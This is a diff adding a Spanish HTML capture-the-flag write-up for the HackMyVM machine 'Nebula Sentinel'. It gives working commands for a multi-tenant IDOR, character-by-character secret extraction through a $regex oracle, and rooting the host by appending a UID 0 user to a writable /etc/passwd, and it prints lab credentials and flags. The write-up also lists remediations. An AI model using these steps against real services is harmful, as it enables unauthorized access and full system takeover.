@@ -1,0 +1,505 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Nebula · HackMyVM · W4lterSec</title>
+<meta name="description" content="Writeup de Nebula Sentinel (192.168.1.36) — IDOR multi-tenant, oráculo de regex ciego en el vault y /etc/passwd escribible.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,500;0,700;0,800;1,400&display=swap" rel="stylesheet">
+<style>
+:root{
+  --green:#00ff41; --green-dim:#0bbd37; --cyan:#22d3ee; --red:#ff3333;
+  --amber:#f5b23e; --bg:#000000; --bg2:#060a07; --card:#0a110c;
+  --border:#15241a; --border-glow:#1f3a28; --fg:#d6e2da; --muted:#6c8277;
+  --heading:#ecfff2;
+  --mono:'JetBrains Mono',ui-monospace,Menlo,Consolas,monospace;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{
+  background:var(--bg); color:var(--fg); font-family:var(--mono);
+  line-height:1.65; overflow-x:hidden; position:relative;
+}
+.bg-grid,.bg-aurora,.matrix{position:fixed;inset:0;z-index:-3;pointer-events:none}
+.bg-grid{
+  background-image:linear-gradient(rgba(0,255,65,.045) 1px,transparent 1px),
+                   linear-gradient(90deg,rgba(0,255,65,.045) 1px,transparent 1px);
+  background-size:42px 42px; mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000 40%,transparent 100%);
+  animation:gridpan 22s linear infinite;
+}
+@keyframes gridpan{to{background-position:42px 42px}}
+.bg-aurora{z-index:-2;
+  background:
+    radial-gradient(60vw 48vh at 15% -5%,rgba(0,255,65,.16),transparent 60%),
+    radial-gradient(55vw 45vh at 92% 8%,rgba(34,211,238,.14),transparent 60%),
+    radial-gradient(50vw 40vh at 50% 110%,rgba(255,51,51,.10),transparent 60%);
+  filter:blur(8px); animation:aurora 16s ease-in-out infinite alternate;
+}
+@keyframes aurora{0%{transform:translate3d(-2%,-1%,0) scale(1)}100%{transform:translate3d(2%,2%,0) scale(1.08)}}
+canvas.matrix{z-index:-3;opacity:.08}
+body::after{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;
+  background:repeating-linear-gradient(transparent 0 2px,rgba(0,0,0,.18) 2px 4px);opacity:.35;mix-blend-mode:multiply}
+.progress{position:fixed;top:0;left:0;height:3px;width:0;z-index:50;
+  background:linear-gradient(90deg,var(--green),var(--cyan));box-shadow:0 0 14px var(--green)}
+.wrap{max-width:960px;margin:0 auto;padding:0 20px}
+section{padding:46px 0;position:relative}
+.eyebrow{color:var(--green);font-size:.72rem;letter-spacing:.32em;text-transform:uppercase;
+  display:inline-flex;align-items:center;gap:9px;margin-bottom:14px}
+.eyebrow::before{content:"";width:26px;height:1px;background:var(--green);box-shadow:0 0 8px var(--green)}
+h2{font-size:clamp(1.5rem,3.6vw,2.15rem);color:var(--heading);font-weight:800;letter-spacing:-.5px;line-height:1.15}
+h2 .num{color:var(--green);opacity:.5;font-weight:700;margin-right:10px}
+h3{color:var(--cyan);font-size:1.05rem;font-weight:700;margin:26px 0 12px;letter-spacing:.3px}
+p{color:var(--fg);margin:12px 0}
+a{color:var(--cyan);text-decoration:none;border-bottom:1px dashed rgba(34,211,238,.4)}
+strong{color:var(--heading);font-weight:700}
+.lead{color:var(--muted);font-size:1.02rem;max-width:64ch}
+.hero{min-height:100vh;display:flex;flex-direction:column;justify-content:center;padding:80px 0 40px}
+.badge-row{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:26px}
+.pill{font-size:.7rem;letter-spacing:.18em;text-transform:uppercase;padding:6px 13px;border-radius:999px;
+  border:1px solid var(--border-glow);background:rgba(0,255,65,.05);color:var(--green-dim)}
+.pill.red{color:var(--red);border-color:rgba(255,51,51,.35);background:rgba(255,51,51,.06)}
+.pill.cyan{color:var(--cyan);border-color:rgba(34,211,238,.35);background:rgba(34,211,238,.06)}
+.hero h1{font-size:clamp(2.6rem,10vw,7rem);font-weight:800;line-height:.92;letter-spacing:-3px;color:var(--heading);
+  position:relative;text-shadow:0 0 34px rgba(0,255,65,.25)}
+.hero h1 .accent{color:var(--green)}
+.glitch{position:relative}
+.glitch::before,.glitch::after{content:attr(data-text);position:absolute;inset:0;overflow:hidden}
+.glitch::before{color:var(--cyan);animation:gl1 3.4s infinite steps(2);clip-path:inset(0 0 62% 0)}
+.glitch::after{color:var(--red);animation:gl2 2.7s infinite steps(2);clip-path:inset(58% 0 0 0)}
+@keyframes gl1{0%,92%,100%{transform:translate(0)}93%{transform:translate(-3px,-1px)}96%{transform:translate(2px,1px)}}
+@keyframes gl2{0%,90%,100%{transform:translate(0)}94%{transform:translate(3px,1px)}97%{transform:translate(-2px,-1px)}}
+.hero .sub{font-size:1.15rem;color:var(--muted);margin-top:22px;min-height:1.6em}
+.type-caret::after{content:"▋";color:var(--green);animation:blink 1s steps(1) infinite;margin-left:2px}
+@keyframes blink{50%{opacity:0}}
+.hero-meta{display:flex;flex-wrap:wrap;gap:26px;margin-top:40px;font-size:.82rem;color:var(--muted)}
+.hero-meta span{color:var(--green)}
+.scroll-hint{margin-top:52px;font-size:.72rem;letter-spacing:.3em;color:var(--muted);text-transform:uppercase;
+  display:inline-flex;align-items:center;gap:10px}
+.scroll-hint .dot{width:6px;height:6px;border-radius:50%;background:var(--green);box-shadow:0 0 10px var(--green);animation:pulse 1.4s infinite}
+@keyframes pulse{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.3;transform:scale(.6)}}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;margin-top:40px}
+.stat{border:1px solid var(--border);border-radius:12px;padding:20px 16px;background:linear-gradient(180deg,var(--card),rgba(0,0,0,.4));
+  text-align:center;position:relative;overflow:hidden}
+.stat .k{font-size:2rem;font-weight:800;color:var(--green);text-shadow:0 0 18px rgba(0,255,65,.4)}
+.stat .l{font-size:.68rem;letter-spacing:.18em;text-transform:uppercase;color:var(--muted);margin-top:6px}
+.stat::before{content:"";position:absolute;top:0;left:-100%;width:100%;height:1px;
+  background:linear-gradient(90deg,transparent,var(--green),transparent);animation:beam 3s linear infinite}
+@keyframes beam{to{left:100%}}
+.reveal{opacity:0;transform:translateY(28px);transition:opacity .7s cubic-bezier(.2,.7,.2,1),transform .7s cubic-bezier(.2,.7,.2,1)}
+.reveal.in{opacity:1;transform:none}
+.reveal[data-d="1"]{transition-delay:.08s}.reveal[data-d="2"]{transition-delay:.16s}
+.reveal[data-d="3"]{transition-delay:.24s}.reveal[data-d="4"]{transition-delay:.32s}
+.card{position:relative;border:1px solid var(--border);border-radius:14px;background:var(--card);
+  padding:24px;overflow:hidden;transition:border-color .3s,transform .3s}
+.card:hover{border-color:var(--border-glow);transform:translateY(-3px)}
+.card.beam::after{content:"";position:absolute;inset:0;border-radius:14px;padding:1px;pointer-events:none;
+  background:conic-gradient(from var(--a,0deg),transparent 70%,var(--green),var(--cyan),transparent 100%);
+  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);-webkit-mask-composite:xor;mask-composite:exclude;
+  animation:spin 5s linear infinite;opacity:.0;transition:opacity .4s}
+.card.beam:hover::after{opacity:1}
+@property --a{syntax:'<angle>';inherits:false;initial-value:0deg}
+@keyframes spin{to{--a:360deg}}
+.spot{position:relative}
+.spot::before{content:"";position:absolute;inset:0;border-radius:14px;opacity:0;transition:opacity .4s;pointer-events:none;
+  background:radial-gradient(260px circle at var(--mx,50%) var(--my,50%),rgba(0,255,65,.10),transparent 60%)}
+.spot:hover::before{opacity:1}
+.flags{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:24px}
+.flag{border-radius:14px;padding:22px;position:relative;overflow:hidden;
+  border:1px solid rgba(0,255,65,.25);background:linear-gradient(135deg,rgba(0,255,65,.07),rgba(0,0,0,.5))}
+.flag.root{border-color:rgba(255,51,51,.3);background:linear-gradient(135deg,rgba(255,51,51,.08),rgba(0,0,0,.5))}
+.flag .t{font-size:.68rem;letter-spacing:.22em;text-transform:uppercase;color:var(--muted);display:flex;align-items:center;gap:8px}
+.flag .v{font-size:.92rem;margin-top:12px;color:var(--green);word-break:break-all;font-weight:500}
+.flag.root .v{color:var(--red)}
+.flag .shine{position:absolute;top:0;left:-150%;width:60%;height:100%;transform:skewX(-20deg);
+  background:linear-gradient(90deg,transparent,rgba(255,255,255,.08),transparent);animation:shine 4.5s ease-in-out infinite}
+@keyframes shine{0%,70%{left:-150%}100%{left:150%}}
+.term{border:1px solid var(--border);border-radius:12px;overflow:hidden;margin:16px 0;background:#04070500;
+  box-shadow:0 20px 60px rgba(0,0,0,.5)}
+.term-bar{display:flex;align-items:center;gap:8px;padding:11px 14px;background:#0b140e;border-bottom:1px solid var(--border)}
+.term-bar .d{width:11px;height:11px;border-radius:50%}
+.d.r{background:#ff5f56}.d.y{background:#ffbd2e}.d.g{background:#27c93f}
+.term-bar .title{margin-left:10px;font-size:.72rem;color:var(--muted);letter-spacing:.1em}
+.term pre{padding:16px 18px;overflow-x:auto;font-size:.82rem;line-height:1.7;background:rgba(0,0,0,.55);color:#cfe9d6;margin:0}
+.term pre .c{color:var(--green)}
+.term pre .p{color:var(--cyan)}
+.term pre .o{color:var(--muted)}
+.term pre .h{color:var(--amber)}
+.term pre .rd{color:var(--red)}
+.timeline{position:relative;margin-top:30px;padding-left:34px}
+.timeline::before{content:"";position:absolute;left:11px;top:6px;bottom:6px;width:2px;
+  background:linear-gradient(180deg,var(--green),var(--cyan),var(--red));box-shadow:0 0 12px rgba(0,255,65,.4)}
+.tnode{position:relative;margin-bottom:26px}
+.tnode::before{content:"";position:absolute;left:-28px;top:3px;width:14px;height:14px;border-radius:50%;
+  background:var(--bg);border:2px solid var(--green);box-shadow:0 0 0 4px rgba(0,255,65,.12),0 0 14px var(--green)}
+.tnode .s{font-size:.68rem;letter-spacing:.2em;text-transform:uppercase;color:var(--green)}
+.tnode .ti{color:var(--heading);font-weight:700;font-size:1.02rem;margin:3px 0 4px}
+.tnode .ds{color:var(--muted);font-size:.9rem}
+.tbl{width:100%;border-collapse:collapse;margin:16px 0;font-size:.84rem}
+.tbl th,.tbl td{text-align:left;padding:11px 13px;border-bottom:1px solid var(--border)}
+.tbl th{color:var(--muted);font-size:.68rem;letter-spacing:.16em;text-transform:uppercase;font-weight:500}
+.tbl td code{color:var(--heading)}
+.tag{font-size:.68rem;padding:3px 9px;border-radius:6px;font-weight:700;letter-spacing:.05em}
+.tag.ok{color:var(--green);background:rgba(0,255,65,.1);border:1px solid rgba(0,255,65,.3)}
+.tag.no{color:var(--red);background:rgba(255,51,51,.1);border:1px solid rgba(255,51,51,.3)}
+.note{border-left:3px solid var(--green);background:rgba(0,255,65,.04);padding:14px 18px;border-radius:0 10px 10px 0;margin:18px 0;color:var(--fg)}
+.note.red{border-color:var(--red);background:rgba(255,51,51,.05)}
+.note .lbl{color:var(--green);font-weight:700;font-size:.75rem;letter-spacing:.14em;text-transform:uppercase;display:block;margin-bottom:5px}
+.note.red .lbl{color:var(--red)}
+.rem{display:grid;gap:12px;margin-top:20px}
+.rem .r{display:grid;grid-template-columns:auto 1fr auto;gap:16px;align-items:start;border:1px solid var(--border);border-radius:12px;padding:16px 18px;background:var(--card)}
+.rem .rn{font-size:1.4rem;font-weight:800;color:var(--green);opacity:.45}
+.rem .rt strong{display:block;color:var(--heading);margin-bottom:4px}
+.rem .rt span{color:var(--muted);font-size:.86rem}
+.sev{font-size:.64rem;padding:4px 9px;border-radius:999px;font-weight:700;letter-spacing:.1em;text-transform:uppercase;white-space:nowrap}
+.sev.crit{color:var(--red);background:rgba(255,51,51,.12);border:1px solid rgba(255,51,51,.35)}
+.sev.high{color:var(--amber);background:rgba(245,178,62,.12);border:1px solid rgba(245,178,62,.35)}
+.sev.med{color:var(--cyan);background:rgba(34,211,238,.1);border:1px solid rgba(34,211,238,.3)}
+footer{padding:50px 0 70px;text-align:center;color:var(--muted);font-size:.8rem;border-top:1px solid var(--border);margin-top:30px}
+footer .ascii{color:var(--green);opacity:.6;white-space:pre;font-size:.6rem;line-height:1.3;display:inline-block;text-align:left;margin-bottom:18px}
+@media(max-width:720px){
+  .stats{grid-template-columns:repeat(2,1fr)}
+  .flags{grid-template-columns:1fr}
+  .rem .r{grid-template-columns:auto 1fr;}
+  .rem .sev{grid-column:2;justify-self:start;margin-top:4px}
+}
+@media(prefers-reduced-motion:reduce){
+  *,*::before,*::after{animation:none!important;transition:none!important}
+  .reveal{opacity:1;transform:none}
+}
+.portfolio-nav{display:flex;flex-wrap:wrap;justify-content:space-between;gap:16px;margin-bottom:28px;font-size:14px;position:relative;z-index:2}.portfolio-nav a{color:var(--green)}.flag .shine{pointer-events:none}.flag .v{user-select:text;-webkit-user-select:text}.flagcopy{min-height:44px;margin-top:14px;padding:10px 16px;border:1px solid var(--green);border-radius:8px;background:#07130b;color:var(--green);cursor:pointer}.flag.root .flagcopy{color:var(--red);border-color:var(--red)}#copy-status{min-height:1.5em}#flags{scroll-margin-top:30px}</style><noscript><style>.reveal{opacity:1!important;transform:none!important}</style></noscript>
+</head>
+<body>
+<div class="bg-grid"></div>
+<div class="bg-aurora"></div>
+<canvas class="matrix"></canvas>
+<div class="progress" id="prog"></div>
+
+<!-- HERO -->
+<header class="hero">
+  <div class="wrap"><nav class="portfolio-nav" aria-label="Navegación del portfolio"><a href="https://github.com/W4lterSec/cybersecurity-labs/tree/main/red-team">← Red Team</a><span>💻 W4lterSec · Nebula</span><a href="#flags">Ver flags</a></nav>
+    <div class="badge-row reveal">
+      <span class="pill">HackMyVM</span>
+      <span class="pill cyan">Linux · Debian 10</span>
+      <span class="pill red">PWNED · user + root</span>
+    </div>
+    <h1 class="reveal"><span class="glitch" data-text="NEBULA">NEBULA</span><span class="accent"> SENTINEL</span></h1>
+    <p class="sub type-caret" id="typed"></p>
+    <div class="hero-meta reveal" data-d="2">
+      <div>TARGET <span>192.168.1.36</span></div>
+      <div>PORTS <span>22 · 80 · 5000</span></div>
+      <div>DATE <span>2026-11-30</span></div>
+      <div>CHAIN <span>IDOR → regex-oracle → passwd</span></div>
+    </div>
+    <div class="stats">
+      <div class="stat reveal" data-d="1"><div class="k" data-count="3">0</div><div class="l">Puertos abiertos</div></div>
+      <div class="stat reveal" data-d="2"><div class="k" data-count="5">0</div><div class="l">Fases de ataque</div></div>
+      <div class="stat reveal" data-d="3"><div class="k" data-count="2">0</div><div class="l">Flags capturadas</div></div>
+      <div class="stat reveal" data-d="4"><div class="k" data-count="0" data-suffix="day">0</div><div class="l">0-days usados</div></div>
+    </div>
+    <div class="scroll-hint reveal" data-d="4"><span class="dot"></span> scroll para iniciar el recorrido</div>
+  </div>
+</header>
+
+<!-- RESUMEN -->
+<section id="resumen">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 00 · Resumen ejecutivo</div>
+    <h2 class="reveal"><span class="num">#</span>TL;DR de la intrusión</h2>
+    <p class="lead reveal" data-d="1">Una API Flask <strong>"Nebula Sentinel"</strong> (gestor de claves multi-tenant) en el puerto 5000. <code>guest:guest</code> da token; un <strong>IDOR con estado</strong> en <code>/api/v2/users</code> permite saltar de tenant y enumerar todo. El núcleo es <code>/api/v2/vault/query</code>: su campo <code>value</code> admite el operador <code>{"$regex":"..."}</code>, convirtiéndolo en un <strong>oráculo de regex ciego</strong> con el que se extrae <code>secure_vault_key</code> carácter a carácter → credenciales SSH. Ya con shell, <code>/etc/passwd</code> es <strong>escribible</strong> → usuario UID 0 → root.</p>
+    <div class="flags" id="flags">
+      <div class="flag reveal" data-d="1"><span class="shine"></span>
+        <div class="t">◈ USER FLAG — nebula</div>
+        <div class="v" id="user-flag">flag{user-e524910706456c67218c8e0d0ae48d56}</div><button class="flagcopy" type="button" data-copy="flag{user-e524910706456c67218c8e0d0ae48d56}" data-copy-target="user-flag" aria-label="Copiar flag de usuario">Copiar flag</button>
+      </div>
+      <div class="flag root reveal" data-d="2"><span class="shine"></span>
+        <div class="t">⚑ ROOT FLAG — uid=0</div>
+        <div class="v" id="root-flag">flag{root-bfbed086118248f84854dddd7766eab0}</div><button class="flagcopy" type="button" data-copy="flag{root-bfbed086118248f84854dddd7766eab0}" data-copy-target="root-flag" aria-label="Copiar flag de root">Copiar flag</button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- RECON -->
+<section id="recon">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 01 · Reconocimiento</div>
+    <h2 class="reveal"><span class="num">#</span>Mapeo de la superficie</h2>
+    <p class="reveal" data-d="1">Host vivo con <strong>TTL 64</strong> (Linux). Tres puertos: SSH, un Apache estático y una <strong>API Flask</strong> en el 5000 — el núcleo de todo.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">nmap — port scan</span></div>
+<pre><span class="p">$</span> <span class="c">nmap -p- --min-rate 3000 -T4 -Pn 192.168.1.36</span>
+<span class="o">PORT     STATE SERVICE</span>
+<span class="h">22/tcp   open  ssh      OpenSSH 8.4</span>
+<span class="o">80/tcp   open  http     Apache (web estática, zh-CN)</span>
+<span class="h">5000/tcp open  http     Werkzeug/3.1.4 Python/3.9.2 — Nebula Sentinel v2.5.1</span>
+
+<span class="p">$</span> <span class="c">curl -s http://192.168.1.36:5000/</span>
+<span class="o">&lt;!-- Legacy API versions: /api/v1/ --&gt;</span>
+<span class="o">X-Sentinel-Debug: None   // cabecera reflejada en cada respuesta</span></pre>
+    </div>
+    <div class="note reveal" data-d="1">
+      <span class="lbl">◢ Lectura entre líneas</span>
+      La web describe una <strong>"función interna de validación de precisión"</strong> que <em>"no devuelve ningún valor en claro"</em>. Ese "validador" es exactamente el oráculo que acabará filtrando el secreto.
+    </div>
+  </div>
+</section>
+
+<!-- API ACCESS -->
+<section id="api">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 02 · Acceso a la API</div>
+    <h2 class="reveal"><span class="num">#</span>Default creds + IDOR multi-tenant</h2>
+    <p class="reveal" data-d="1"><code>guest:guest</code> entrega un token. <code>POST /api/v2/users</code> valida el token pero <strong>confía en el <code>tenant_id</code> del cuerpo</strong> y lo escribe en la sesión server-side — un <strong>IDOR con estado</strong> que rompe el aislamiento entre inquilinos.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">login + tenant-switch</span></div>
+<pre><span class="p">$</span> <span class="c">curl -s -X POST .../api/v2/login -d '{"username":"guest","password":"guest"}'</span>
+<span class="o">{"access_level":"guest","tenant_id":"public","token":"..."}</span>
+
+<span class="p">$</span> <span class="c"># muta el tenant de MI sesión y lista todos los usuarios</span>
+<span class="p">$</span> <span class="c">curl -s -X POST .../api/v2/users -H "Authorization: Bearer $T" -d '{"tenant_id":"system"}'</span>
+<span class="p">$</span> <span class="c">curl -s -X POST .../api/v2/users/list -H "Authorization: Bearer $T" -d '{}'</span>
+<span class="h">admin(system,admin)  jdoe(finance,manager)  asmith(hr,user)  mlee(engineering,user)  guest</span>
+<span class="o"># 6 claves de vault enumerables, pero el VALOR nunca se muestra a un no-admin</span></pre>
+    </div>
+    <div class="note reveal" data-d="1">
+      <span class="lbl">◢ Nota</span>
+      El login <code>mlee:test</code> es crackeable (rockyou ~166k) pero <strong>no hace falta</strong>: el oráculo funciona desde <code>guest</code> tras el IDOR.
+    </div>
+  </div>
+</section>
+
+<!-- ORACLE -->
+<section id="oracle">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 03 · Explotación</div>
+    <h2 class="reveal"><span class="num">#</span>Oráculo de regex ciego</h2>
+    <p class="reveal" data-d="1">El endpoint oculto <code>POST /api/v2/vault/query</code> (la "validación de precisión") exige que <code>value</code> sea un <strong>operador</strong>. Acepta <code>{"$regex":"..."}</code> y responde <code>match_count</code> 1/0 — un oráculo booleano = extracción <strong>carácter a carácter</strong>.</p>
+    <div class="card beam spot reveal" data-d="1">
+      <table class="tbl">
+        <thead><tr><th>Cuerpo en <code>/vault/query</code></th><th>Respuesta</th></tr></thead>
+        <tbody>
+          <tr><td><code>"value":"x"</code></td><td><span class="tag no">Invalid — "value must be {$regex}"</span></td></tr>
+          <tr><td><code>"value":{"$regex":".*"}</code></td><td><span class="tag ok">match_count: 1</span></td></tr>
+          <tr><td><code>"value":{"$regex":"^a"}</code></td><td><span class="tag no">match_count: 0</span></td></tr>
+          <tr><td><code>"value":{"$regex":"^b"}</code></td><td><span class="tag ok">match_count: 1</span></td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">extracción char-a-char</span></div>
+<pre><span class="p">$</span> <span class="c"># anclar ^prefijo, escapando cada candidato con re.escape()</span>
+<span class="c">while not match("^"+re.escape(val)+"$"):
+    val += next(c for c in charset if match("^"+re.escape(val+c)))</span>
+<span class="o">[ 1] b   [ 8] bmVidWxh   [16] bmVidWxhOk4zYnVs ...</span>
+<span class="h">VALUE = bmVidWxhOk4zYnVsQEFkbTFuMjAyNSE=</span>
+
+<span class="p">$</span> <span class="c">echo 'bmVidWxhOk4zYnVsQEFkbTFuMjAyNSE=' | base64 -d</span>
+<span class="rd">nebula:N3bul@Adm1n2025!</span></pre>
+    </div>
+    <div class="note red reveal" data-d="1">
+      <span class="lbl">⚠ Por qué fallaba la fuerza bruta</span>
+      El servidor topa a ~80 req/s: adivinar el valor con un diccionario es inviable. El valor <strong>no se adivina, se extrae</strong> con el oráculo regex — ese es el truco del diseño.
+    </div>
+  </div>
+</section>
+
+<!-- FOOTHOLD -->
+<section id="user">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 04 · Acceso inicial</div>
+    <h2 class="reveal"><span class="num">#</span>SSH nebula → User Flag</h2>
+    <p class="reveal" data-d="1">El secreto del vault es una credencial SSH. Un <strong>binario <code>id</code> falso</strong> (SUID, primero en el PATH) intenta despistar mostrando <code>uid=0</code>.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">ssh nebula@nebula</span></div>
+<pre><span class="p">$</span> <span class="c">ssh nebula@192.168.1.36</span>  <span class="o"># N3bul@Adm1n2025!</span>
+<span class="p">nebula@nebula:~$</span> <span class="c">id</span>
+<span class="rd">uid=0(root) ...</span>   <span class="o"># ← mentira (SUID /usr/local/bin/id)</span>
+<span class="p">nebula@nebula:~$</span> <span class="c">/usr/bin/id</span>
+<span class="h">uid=1000(nebula) gid=1000(nebula) groups=1000(nebula)</span>   <span class="o"># la realidad</span>
+<span class="p">nebula@nebula:~$</span> <span class="c">cat user.txt</span>
+<span class="h">flag{user-e524910706456c67218c8e0d0ae48d56}</span></pre>
+    </div>
+  </div>
+</section>
+
+<!-- PRIVESC -->
+<section id="root">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 05 · Escalada de privilegios</div>
+    <h2 class="reveal"><span class="num">#</span>/etc/passwd escribible → root</h2>
+    <p class="reveal" data-d="1">Buscando ficheros escribibles aparece la joya: <code>/etc/passwd</code> está <strong><code>chown</code> a <code>nebula</code></strong>. Se añade un usuario con <strong>UID 0</strong> y contraseña propia.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">root shell</span></div>
+<pre><span class="p">nebula@nebula:~$</span> <span class="c">find / -writable -type f 2>/dev/null | grep etc</span>
+<span class="h">/etc/passwd</span>
+<span class="p">nebula@nebula:~$</span> <span class="c">ls -la /etc/passwd</span>
+<span class="rd">-rw-r--r-- 1 nebula nebula 1486 /etc/passwd</span>   <span class="o"># owner = nebula ✔</span>
+
+<span class="p">nebula@nebula:~$</span> <span class="c">openssl passwd -6 'Pwned123!'</span>   <span class="o"># → $6$aGry...</span>
+<span class="p">nebula@nebula:~$</span> <span class="c">python3 -c "open('/etc/passwd','a').write('hx:\$6\$aGry...:0:0:root:/root:/bin/bash\n')"</span>
+<span class="p">nebula@nebula:~$</span> <span class="c">su hx</span>   <span class="o"># Pwned123!</span>
+<span class="rd">root@nebula:~# id</span>
+<span class="rd">uid=0(root) gid=0(root) groups=0(root)</span>
+<span class="p">root@nebula:~#</span> <span class="c">cat /root/root.txt</span>
+<span class="h">flag{root-bfbed086118248f84854dddd7766eab0}</span></pre>
+    </div>
+    <div class="note red reveal" data-d="1">
+      <span class="lbl">⚠ Detalle de campo</span>
+      <code>sed -i</code> <strong>falla</strong> al editar <code>/etc/passwd</code>: crea un temporal en <code>/etc/</code> (directorio no escribible). Hay que escribir in-place con <code>&gt;</code> o con Python.
+    </div>
+    <div class="note reveal" data-d="1">
+      <span class="lbl">◢ Vía alternativa (kernel LPE)</span>
+      Debian 10, kernel <code>4.19.316</code> → vulnerable a <strong>CVE-2026-31431 ("Copy Fail")</strong> en <code>algif_aead</code> (PoC <code>tgies/copy-fail-c</code>). Es el root "previsto", pero el <code>/etc/passwd</code> escribible es más directo y sin riesgo de <em>panic</em>.
+    </div>
+  </div>
+</section>
+
+<!-- TIMELINE -->
+<section id="timeline">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 06 · Kill chain</div>
+    <h2 class="reveal"><span class="num">#</span>Ruta completa de la intrusión</h2>
+    <div class="timeline">
+      <div class="tnode reveal" data-d="1"><div class="s">Recon</div><div class="ti">Puertos 22 / 80 / 5000 · API Nebula Sentinel</div><div class="ds">Flask/Werkzeug, pista de "validación de precisión".</div></div>
+      <div class="tnode reveal" data-d="1"><div class="s">API</div><div class="ti">guest:guest → token</div><div class="ds">Credenciales por defecto, nivel guest.</div></div>
+      <div class="tnode reveal" data-d="2"><div class="s">IDOR</div><div class="ti">tenant-switch con estado</div><div class="ds">POST /users confía en tenant_id → enum cross-tenant.</div></div>
+      <div class="tnode reveal" data-d="2"><div class="s">Oráculo</div><div class="ti">$regex en /vault/query → secure_vault_key</div><div class="ds">Extracción char-a-char → nebula:N3bul@Adm1n2025!</div></div>
+      <div class="tnode reveal" data-d="3"><div class="s">User</div><div class="ti">SSH nebula → user.txt</div><div class="ds">Sorteando el id SUID mentiroso.</div></div>
+      <div class="tnode reveal" data-d="3"><div class="s">Root</div><div class="ti">/etc/passwd escribible → usuario UID 0</div><div class="ds">su → root.txt. (Alt: CVE-2026-31431.)</div></div>
+    </div>
+  </div>
+</section>
+
+<!-- REMEDIATION -->
+<section id="fix">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 07 · Remediación</div>
+    <h2 class="reveal"><span class="num">#</span>Cómo blindar Nebula Sentinel</h2>
+    <div class="rem">
+      <div class="r reveal" data-d="1"><div class="rn">01</div><div class="rt"><strong>Credenciales por defecto <code>guest:guest</code></strong><span>Eliminar cuentas demo; forzar cambio de contraseña en el primer uso.</span></div><span class="sev med">Media</span></div>
+      <div class="r reveal" data-d="2"><div class="rn">02</div><div class="rt"><strong>IDOR con estado — <code>tenant_id</code> del cuerpo muta la sesión</strong><span>Derivar el tenant del token autenticado, nunca de un parámetro del cliente. Autorización por objeto (BOLA).</span></div><span class="sev high">Alta</span></div>
+      <div class="r reveal" data-d="3"><div class="rn">03</div><div class="rt"><strong>Oráculo de regex en <code>/vault/query</code></strong><span>No exponer un oráculo de coincidencia sobre secretos. Comparar el valor completo en tiempo constante; prohibir operadores (<code>$regex</code>) en la entrada; rate-limit.</span></div><span class="sev crit">Crítica</span></div>
+      <div class="r reveal" data-d="4"><div class="rn">04</div><div class="rt"><strong><code>/etc/passwd</code> propiedad de un usuario sin privilegios</strong><span><code>chown root:root /etc/passwd</code> y modo <code>644</code>. Auditar propietarios/permisos de ficheros del sistema.</span></div><span class="sev crit">Crítica</span></div>
+      <div class="r reveal" data-d="4"><div class="rn">05</div><div class="rt"><strong>Kernel sin parchear (CVE-2026-31431)</strong><span>Actualizar el kernel a la versión corregida; SELinux/AppArmor en <em>enforcing</em>.</span></div><span class="sev high">Alta</span></div>
+    </div>
+  </div>
+</section>
+
+<footer>
+  <div class="wrap">
+<div class="ascii">  _  _ ___ ___ _   _ _      _
+ | \| | __| _ ) | | | |    /_\
+ | .` | _|| _ \ |_| | |__ / _ \
+ |_|\_|___|___/\___/|____/_/ \_\  // pwned</div>
+    <p>Nebula Sentinel · 192.168.1.36 · writeup para laboratorio autorizado (HackMyVM).</p>
+    <p style="margin-top:6px;opacity:.6">Uso educativo / pentesting autorizado · 2026-11-30</p>
+  </div>
+<p id="copy-status" role="status" aria-live="polite"></p></footer>
+
+<script>
+  /* ---- copy buttons ---- */
+  var copyStatus = document.getElementById('copy-status');
+  function legacyCopy(value){
+    var active = document.activeElement;
+    var field = document.createElement('textarea');
+    field.value = value;
+    field.setAttribute('readonly', '');
+    field.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+    document.body.appendChild(field);
+    field.focus({preventScroll:true});
+    field.select();
+    field.setSelectionRange(0, value.length);
+    var copied = false;
+    try { copied = document.execCommand('copy'); } catch(error) {}
+    field.remove();
+    if(active && typeof active.focus === 'function') active.focus({preventScroll:true});
+    return copied;
+  }
+  async function copyText(value){
+    if(navigator.clipboard && window.isSecureContext){
+      try { await navigator.clipboard.writeText(value); return true; } catch(error) {}
+    }
+    return legacyCopy(value);
+  }
+  document.querySelectorAll('button[data-copy]').forEach(function(b){
+    var originalLabel = b.textContent;
+    var resetTimer;
+    b.addEventListener('click', async function(){
+      clearTimeout(resetTimer);
+      var value = b.getAttribute('data-copy');
+      var copied = await copyText(value);
+      var targetId = b.getAttribute('data-copy-target');
+      if(copied){
